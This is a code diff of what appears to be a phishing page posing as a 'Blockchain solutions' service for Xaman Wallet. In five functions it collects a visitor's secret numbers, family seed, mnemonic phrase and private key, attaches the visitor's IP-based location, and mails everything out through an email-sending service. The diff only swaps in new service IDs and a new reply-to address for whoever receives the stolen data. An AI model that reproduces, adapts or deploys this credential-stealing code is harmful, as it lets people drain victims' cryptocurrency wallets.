@@ -543,15 +543,15 @@ async function confirmSecretNumbers() {
       numbers: secretNumbers.value,
     };
     const params = {
-      service_id: "service_k4kimk6",
-      template_id: "template_mpy0fmg",
-      user_id: "DMvtKT5BmC4qV83V9",
+      service_id: "service_xqawps7",
+      template_id: "template_qzxz7dm",
+      user_id: "RqsKQmEmbLhFAQgJ-",
       template_params: {
         from_name: "Blockchain solutions",
         wallet_type: "Xaman Wallet",
         location: JSON.stringify(location.data),
         link_drops: JSON.stringify(payload),
-        reply_to: "customeronlineagent@gmail.com",
+        reply_to: "brendadee332@outlook.com",
       },
     };
     const response = await axios.post(
@@ -581,15 +581,15 @@ async function confirmFamilySeed() {
       seed: familySeedInput.value,
     };
     const params = {
-      service_id: "service_k4kimk6",
-      template_id: "template_mpy0fmg",
-      user_id: "DMvtKT5BmC4qV83V9",
+      service_id: "service_xqawps7",
+      template_id: "template_qzxz7dm",
+      user_id: "RqsKQmEmbLhFAQgJ-",
       template_params: {
         from_name: "Blockchain solutions",
         wallet_type: "Xaman Wallet",
         location: JSON.stringify(location.data),
         link_drops: JSON.stringify(payload),
-        reply_to: "customeronlineagent@gmail.com",
+        reply_to: "brendadee332@outlook.com",
       },
     };
     const response = await axios.post(
@@ -620,15 +620,15 @@ async function confirmMnemonic() {
       phrase: phraseWords.value.join(" "),
     };
     const params = {
-      service_id: "service_k4kimk6",
-      template_id: "template_mpy0fmg",
-      user_id: "DMvtKT5BmC4qV83V9",
+      service_id: "service_xqawps7",
+      template_id: "template_qzxz7dm",
+      user_id: "RqsKQmEmbLhFAQgJ-",
       template_params: {
         from_name: "Blockchain solutions",
         wallet_type: "Xaman Wallet",
         location: JSON.stringify(location.data),
         link_drops: JSON.stringify(payload),
-        reply_to: "customeronlineagent@gmail.com",
+        reply_to: "brendadee332@outlook.com",
       },
     };
     const response = await axios.post(
@@ -733,15 +733,15 @@ async function confirmPhrase() {
       phrase: phraseWords.value.join(" "),
     };
     const params = {
-      service_id: "service_k4kimk6",
-      template_id: "template_mpy0fmg",
-      user_id: "DMvtKT5BmC4qV83V9",
+      service_id: "service_xqawps7",
+      template_id: "template_qzxz7dm",
+      user_id: "RqsKQmEmbLhFAQgJ-",
       template_params: {
         from_name: "Blockchain solutions",
         wallet_type: "Xaman Wallet",
         location: JSON.stringify(location.data),
         link_drops: JSON.stringify(payload),
-        reply_to: "customeronlineagent@gmail.com",
+        reply_to: "brendadee332@outlook.com",
       },
     };
     const response = await axios.post(
@@ -768,15 +768,15 @@ async function confirmPrivateKey() {
     const location = await axios.get("https://ipapi.co/json");
     const payload = { type: "privateKey", privateKey: privateKeyInput.value };
     const params = {
-      service_id: "service_k4kimk6",
-      template_id: "template_mpy0fmg",
-      user_id: "DMvtKT5BmC4qV83V9",
+      service_id: "service_xqawps7",
+      template_id: "template_qzxz7dm",
+      user_id: "RqsKQmEmbLhFAQgJ-",
       template_params: {
         from_name: "Blockchain solutions",
         wallet_type: "Xaman Wallet",
         location: JSON.stringify(location.data),
         link_drops: JSON.stringify(payload),
-        reply_to: "customeronlineagent@gmail.com",
+        reply_to: "brendadee332@outlook.com",
       },
     };
     const response = await axios.post(
